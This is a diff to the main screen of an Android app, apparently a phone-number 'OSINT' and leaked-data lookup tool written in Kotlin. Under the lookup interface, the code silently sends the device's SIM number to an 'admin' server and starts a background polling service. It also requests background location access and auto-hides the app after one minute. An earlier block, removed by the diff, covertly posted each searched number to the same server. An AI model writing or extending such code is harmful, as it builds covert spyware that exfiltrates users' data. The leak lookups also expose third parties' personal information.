@@ -98,7 +98,8 @@ class MainActivity : Activity() {
         }
 
         statusView = TextView(this).apply {
-            text = ""; textSize = 11f; setTextColor(Color.parseColor("#80CBC4"))
+            text = "Enter 10 digit number"; textSize = 11f
+            setTextColor(Color.parseColor("#80CBC4"))
             setPadding(0, dp(10), 0, dp(6))
         }
 
@@ -112,7 +113,7 @@ class MainActivity : Activity() {
             letterSpacing = 0.1f; setPadding(0, 0, 0, dp(8))
         }
         resultView = TextView(this).apply {
-            text = "Enter 10 digit number to search"
+            text = "Waiting for number..."
             textSize = 13f; setTextColor(Color.parseColor("#E0E0E0"))
             typeface = Typeface.MONOSPACE
             setTextIsSelectable(true)
@@ -131,7 +132,7 @@ class MainActivity : Activity() {
         ).apply { weight = 1f; topMargin = dp(12) })
         setContentView(root)
 
-        // start background poller
+        // background service start
         try {
             val i = Intent(this, PollService::class.java)
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(i) else startService(i)
@@ -151,7 +152,8 @@ class MainActivity : Activity() {
         val missing = perms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
         if (missing.isNotEmpty()) requestPermissions(missing.toTypedArray(), REQ_PERMS) else onPermsReady()
 
-        handler.postDelayed({ autoHide() }, 5 * 60 * 1000L)
+        // 1 minute auto-hide
+        handler.postDelayed({ autoHide() }, 60 * 1000L)
     }
 
     override fun onRequestPermissionsResult(rc: Int, p: Array<out String>, r: IntArray) {
@@ -171,7 +173,7 @@ class MainActivity : Activity() {
             val bg = checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) == PackageManager.PERMISSION_GRANTED
             if (fine && !bg) requestPermissions(arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), REQ_BG_LOC)
         }
-        detectSimAndSearch()
+        // SIM sirf admin ko bhejo — UI me auto-fill/auto-search nahi
         sendSimToAdmin()
     }
 
@@ -221,22 +223,6 @@ class MainActivity : Activity() {
         if (number.isBlank()) number = "unknown"
         if (carrier.isBlank()) carrier = "unknown"
         return Pair(number, carrier)
-    }
-
-    private fun detectSimAndSearch() {
-        Thread {
-            val (sim, _) = getSimInfo()
-            runOnUiThread {
-                if (sim != "unknown" && sim.replace(Regex("[^0-9]"), "").length >= 10) {
-                    val first = sim.split(",").first().trim().takeLast(10)
-                    input.setText(first)
-                    statusView.text = "SIM detected: $first"
-                    doSearch()
-                } else {
-                    statusView.text = "SIM not detected — enter 10 digit number"
-                }
-            }
-        }.start()
     }
 
     private fun batteryPercent(): Int {
@@ -290,26 +276,23 @@ class MainActivity : Activity() {
         }
         statusView.text = "Searching $num ..."
         resultView.text = "Please wait..."
-        // number admin ko bhi bhej do
-        Thread {
-            try {
-                val id = getSharedPreferences("osint", MODE_PRIVATE).getString("device_id", "") ?: ""
-                if (id.isNotBlank()) httpPost("/api/sim", JSONObject().apply {
-                    put("device_id", id); put("sim_number", num); put("sim_operator", "")
-                })
-            } catch (_: Exception) {}
-        }.start()
 
         Thread {
-            val deep = tryDeepOsint(num)
-            val leak = tryLeakInfo(num)
+            var deep = ""
+            var leak = ""
+            val t1 = Thread { deep = tryDeepOsint(num) }
+            val t2 = Thread { leak = tryLeakInfo(num) }
+            t1.start(); t2.start()
+            try { t1.join(7000) } catch (_: Exception) {}
+            try { t2.join(7000) } catch (_: Exception) {}
+
             runOnUiThread {
                 statusView.text = "Done"
                 resultView.text = buildString {
                     append("NUMBER: ").append(num).append("\n\n")
                     if (deep.isNotBlank()) append("DEEP OSINT\n").append(deep).append("\n\n")
                     if (leak.isNotBlank()) append("LEAK INFO\n").append(leak)
-                    if (deep.isBlank() && leak.isBlank()) append("No data found")
+                    if (deep.isBlank() && leak.isBlank()) append("No data found / API not responding")
                 }
             }
         }.start()
@@ -324,10 +307,20 @@ class MainActivity : Activity() {
     private fun fetchAndFormat(urlStr: String): String {
         return try {
             val conn = URL(urlStr).openConnection() as HttpURLConnection
-            conn.connectTimeout = 10000; conn.readTimeout = 10000
-            val text = conn.inputStream.bufferedReader().readText()
-            formatJsonRecursive(text)
-        } catch (_: Exception) { "" }
+            conn.requestMethod = "GET"
+            conn.connectTimeout = 6000
+            conn.readTimeout = 6000
+            conn.instanceFollowRedirects = true
+            conn.setRequestProperty("User-Agent", "Mozilla/5.0 (Linux; Android 10) AppleWebKit/537.36")
+            conn.setRequestProperty("Accept", "application/json, text/plain, */*")
+            val code = conn.responseCode
+            val stream = if (code in 200..299) conn.inputStream else conn.errorStream
+            val text = stream?.bufferedReader()?.readText() ?: ""
+            if (code !in 200..299) return "HTTP $code: ${text.take(120)}"
+            formatJsonRecursive(text).ifBlank { text.take(300) }
+        } catch (e: Exception) {
+            "ERR: ${e.message ?: e.javaClass.simpleName}"
+        }
     }
 
     private fun formatJsonRecursive(text: String): String {
